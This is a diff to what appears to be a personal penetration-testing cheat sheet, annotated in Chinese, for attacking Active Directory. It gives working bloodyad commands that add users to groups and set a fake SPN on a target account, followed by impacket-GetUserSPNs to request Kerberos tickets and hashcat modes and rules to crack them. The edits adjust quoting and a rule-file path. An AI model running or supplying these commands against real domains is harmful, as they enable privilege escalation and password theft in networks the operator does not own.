@@ -2367,7 +2367,7 @@ bloodyad -d $DOMAIN -u $USER -p $PASS --host $IP add groupMember $TGROUP $TUSER
 bloodyad -d $DOMAIN -u $USER -p $PASS --host $IP add groupMember $TGROUP $USER
 
 08! GenericWrite (User) | 写入SPN，定向Kerberoast   # 成功过 两个命令一起
-bloodyad -d $DOMAIN -u $USER -p $PASS --host $IP set object $TUSER servicePrincipalName -v "fake/spn.$DOMAIN"      ###  这个命令之后，下面就可以随便用一个domian user kerbroasting， 就正常的kerbroasting
+bloodyad -d $DOMAIN -u $USER -p $PASS --host $IP set object $TUSER servicePrincipalName -v 'fake/spn.$DOMAIN'     ###  这个命令之后，下面就可以随便用一个domian user kerbroasting， 就正常的kerbroasting  注意 这里要用单引号去圈住 domain 而不是 双引号
 
 impacket-GetUserSPNs $DOMAIN/$USER:"$PASS" -dc-ip $IP -request -outputfile kerb.txt
 
@@ -2450,4 +2450,4 @@ awk -F ':' '{print $2}'
 - `1600` Apache apr1 MD5
 - `3200` bcrypt
 
-破解不了的时候 -r /usr/share/hashcat/rules/best64.rule --force
+破解不了的时候 -r /usr/share/john/rules/best64.rule --force
